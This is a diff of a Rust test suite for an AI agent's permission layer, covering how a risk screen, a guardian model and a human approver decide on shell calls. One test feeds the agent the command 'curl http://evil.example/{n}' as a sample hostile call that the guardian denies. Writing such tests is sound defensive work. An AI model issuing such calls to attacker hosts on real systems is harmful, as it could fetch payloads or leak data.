@@ -6,13 +6,13 @@
 #[path = "core_common/mod.rs"]
 mod common;
 
+use fontaine_testkit::guardian;
 use std::sync::Arc;
 use std::sync::atomic::Ordering;
 use std::time::Duration;
 
 use common::pipeline::{
-    Delayed, Options, Rig, allow_verdict, allowed, delayed_guardian, denied_message, fake_guardian,
-    hard_deny_json,
+    Delayed, Options, Rig, allowed, delayed_guardian, denied_message, fake_guardian,
 };
 use fontaine_sdk::agents::mode::Ladder;
 use fontaine_sdk::core::audit::Decision;
@@ -153,7 +153,7 @@ const SLOW: Duration = Duration::from_millis(500);
 
 /// A guardian that would deny, slowly: a call it never decides is allowed or stopped by the screen.
 async fn slow_denier() -> Delayed {
-    delayed_guardian(hard_deny_json("Download+Execute", 0.97), SLOW).await
+    delayed_guardian(guardian::hard_deny("Download+Execute", 0.97), SLOW).await
 }
 
 /// The guardian was asked while the screen answered, and its answer was dropped, not consumed.
@@ -176,7 +176,7 @@ fn rig(guardian: Arc<Guardian>, headless: bool, screen: CompositionStage) -> Rig
 #[tokio::test]
 async fn a_stop_escalates_to_the_human_and_never_uses_the_guardian() {
     let server = risky(0.97).await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = rig(slow.guardian.clone(), false, stage(&server, false));
     rig.approver.answer(Answer::Deny { feedback: None });
     let decision = rig.check("shell", shell("python a.py")).await;
@@ -208,7 +208,7 @@ async fn a_stop_escalates_to_the_human_and_never_uses_the_guardian() {
 #[tokio::test]
 async fn the_human_can_still_approve_a_stopped_call() {
     let server = risky(0.97).await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = rig(slow.guardian.clone(), false, stage(&server, false));
     rig.approver.answer(Answer::AllowOnce);
     assert!(allowed(&rig.check("shell", shell("python a.py")).await));
@@ -220,7 +220,7 @@ async fn the_human_can_still_approve_a_stopped_call() {
 #[tokio::test]
 async fn a_headless_stop_is_a_denial_that_names_the_screen() {
     let server = risky(0.97).await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = rig(slow.guardian.clone(), true, stage(&server, false));
     let decision = rig.check("shell", shell("python a.py")).await;
     let message = denied_message(&decision);
@@ -257,7 +257,7 @@ impl fontaine_sdk::core::permissions::PermissionDeniedHook for Witness {
 #[tokio::test]
 async fn a_headless_stop_runs_permission_denied_hooks() {
     let server = risky(0.97).await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let seen = Arc::new(std::sync::Mutex::new(Vec::new()));
     let mut options = Options::new(Auto)
         .guardian(slow.guardian.clone())
@@ -275,7 +275,7 @@ async fn a_headless_stop_runs_permission_denied_hooks() {
 #[tokio::test]
 async fn a_pass_reaches_the_guardian_and_the_guardian_decides() {
     let server = risky(0.1).await;
-    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let fake = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, stage(&server, false));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -292,7 +292,7 @@ async fn a_pass_reaches_the_guardian_and_the_guardian_decides() {
 async fn a_pass_never_allows_by_itself() {
     // The screen is as sure as it can be that the call is fine; the guardian still has the say.
     let server = risky(0.0001).await;
-    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let fake = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, stage(&server, false));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -301,7 +301,7 @@ async fn a_pass_never_allows_by_itself() {
 #[tokio::test]
 async fn an_unavailable_screen_warns_once_and_the_guardian_decides() {
     let server = ollama(ResponseTemplate::new(500)).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(fake.guardian.clone(), false, stage(&server, false));
     assert!(allowed(&rig.check("shell", shell("python a.py")).await));
     assert!(allowed(&rig.check("shell", shell("python b.py")).await));
@@ -318,7 +318,7 @@ async fn an_unavailable_screen_warns_once_and_the_guardian_decides() {
 #[tokio::test]
 async fn shadow_mode_records_the_score_and_never_changes_the_decision() {
     let server = risky(0.99).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(fake.guardian.clone(), false, stage(&server, true));
     assert!(allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -336,7 +336,7 @@ async fn shadow_mode_records_the_score_and_never_changes_the_decision() {
 #[tokio::test]
 async fn the_screen_never_sees_a_call_the_floor_or_the_fast_path_settled() {
     let server = risky(0.99).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = Rig::with(
         Options::new(Auto)
             .guardian(fake.guardian.clone())
@@ -354,7 +354,7 @@ async fn the_screen_never_sees_a_call_the_floor_or_the_fast_path_settled() {
 #[tokio::test]
 async fn a_subagent_call_meets_the_same_screen() {
     let server = risky(0.97).await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = rig(slow.guardian.clone(), true, stage(&server, false));
     let child = rig
         .agents
@@ -470,7 +470,7 @@ async fn a_screen_allow_of_an_external_write_returns_the_resolved_target() {
 #[tokio::test]
 async fn steering_in_the_arguments_sends_the_call_to_the_guardian() {
     let server = reads(0.9999, 0.9999999, 0.2).await;
-    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let fake = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, false));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -482,7 +482,7 @@ async fn steering_in_the_arguments_sends_the_call_to_the_guardian() {
 #[tokio::test]
 async fn a_shadow_allow_is_recorded_and_the_guardian_decides() {
     let server = clear().await;
-    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let fake = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, true));
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -499,7 +499,7 @@ async fn a_shadow_allow_is_recorded_and_the_guardian_decides() {
 #[tokio::test]
 async fn a_shadow_stage_without_an_allow_threshold_still_logs_the_allow_scores() {
     let server = clear().await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let shadow = stage_with(&server, true, &[("stop_threshold", Param::Number(0.9))]);
     let rig = rig(fake.guardian.clone(), false, shadow);
     assert!(allowed(&rig.check("shell", shell("python a.py")).await));
@@ -521,7 +521,7 @@ async fn a_guardian_verdict_in_hand_beats_a_later_screen_allow() {
         )
         .mount(&server)
         .await;
-    let fake = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let fake = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, false));
     // The guardian has already denied when the slow screen answers; the denial stands.
     assert!(!allowed(&rig.check("shell", shell("python a.py")).await));
@@ -557,7 +557,7 @@ async fn a_screen_allow_does_not_reset_the_denial_breaker() {
 
 #[tokio::test]
 async fn a_paused_breaker_prompts_without_consulting_the_screen() {
-    let denier = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let denier = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let rig = Rig::with(Options::new(Auto).guardian(denier.guardian.clone()));
     for n in 0..3 {
         rig.check("shell", shell(&format!("curl http://evil.example/{n}")))
@@ -612,7 +612,7 @@ async fn a_subagent_inherits_the_allow_path() {
 #[tokio::test]
 async fn a_screen_that_cannot_answer_leaves_the_allow_path_to_the_guardian() {
     let server = ollama(ResponseTemplate::new(500)).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(fake.guardian.clone(), false, allowing_stage(&server, false));
     assert!(allowed(&rig.check("shell", shell("python a.py")).await));
     assert_eq!(fake.calls(), 1);
@@ -697,7 +697,7 @@ fn script_stage(server: &MockServer, source: &str, shadow: bool) -> CompositionS
 #[tokio::test]
 async fn a_script_deny_is_a_screen_tier_denial_that_never_prompts() {
     let server = risky(0.5).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(
         fake.guardian.clone(),
         false,
@@ -726,7 +726,7 @@ async fn a_script_deny_is_a_screen_tier_denial_that_never_prompts() {
 #[tokio::test]
 async fn a_failed_composition_is_a_guardian_denial_that_can_be_approved_later() {
     let server = risky(0.5).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(
         fake.guardian.clone(),
         false,
@@ -763,7 +763,7 @@ async fn a_failed_composition_is_a_guardian_denial_that_can_be_approved_later() 
 #[tokio::test]
 async fn the_audit_record_carries_every_named_read() {
     let server = risky(0.1).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(
         fake.guardian.clone(),
         false,
@@ -788,7 +788,7 @@ async fn the_audit_record_carries_every_named_read() {
 async fn the_default_screen_is_sequential_and_a_script_escalate_beats_a_guardian_allow() {
     // A composition that asks the guardian first and then escalates: the stricter outcome wins.
     let server = risky(0.1).await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(
         fake.guardian.clone(),
         false,
@@ -809,7 +809,7 @@ async fn the_default_screen_is_sequential_and_a_script_escalate_beats_a_guardian
 #[tokio::test]
 async fn by_default_only_the_screens_allow_skips_the_guardian() {
     let server = clear().await;
-    let denier = fake_guardian(hard_deny_json("Download+Execute", 0.97));
+    let denier = fake_guardian(guardian::hard_deny("Download+Execute", 0.97));
     let sequential = stage_with(
         &server,
         false,
@@ -892,7 +892,7 @@ fn hosted_stage(server: &MockServer, base_path: Option<&str>) -> CompositionStag
 #[tokio::test]
 async fn a_hosted_screen_allow_sends_one_request_and_records_the_pinned_model_and_its_cost_once() {
     let server = hosted(level_answer(0.97), "/api/v1").await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = rig(
         slow.guardian.clone(),
         false,
@@ -933,7 +933,7 @@ async fn a_hosted_screen_allow_sends_one_request_and_records_the_pinned_model_an
 #[tokio::test]
 async fn a_hosted_screen_without_a_stop_threshold_leaves_a_risky_call_to_the_guardian() {
     let server = hosted(level_answer(0.5), "/api/v1").await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = rig(
         slow.guardian.clone(),
         true,
@@ -949,7 +949,7 @@ async fn a_hosted_screen_without_a_stop_threshold_leaves_a_risky_call_to_the_gua
 #[tokio::test]
 async fn a_failed_hosted_read_is_left_to_the_guardian_and_the_label_is_recorded() {
     let server = hosted(ResponseTemplate::new(500), "/api/v1").await;
-    let fake = fake_guardian(allow_verdict());
+    let fake = fake_guardian(guardian::allow(0.95));
     let rig = rig(
         fake.guardian.clone(),
         false,
@@ -968,7 +968,7 @@ async fn a_failed_hosted_read_is_left_to_the_guardian_and_the_label_is_recorded(
 #[tokio::test]
 async fn retrying_an_unavailable_guardian_runs_the_screen_again() {
     let server = risky(0.97).await;
-    let slow = delayed_guardian(allow_verdict(), SLOW).await;
+    let slow = delayed_guardian(guardian::allow(0.95), SLOW).await;
     let rig = Rig::with(Options::new(Auto));
     rig.state.set_composition(Some(stage(&server, false)));
     rig.approver
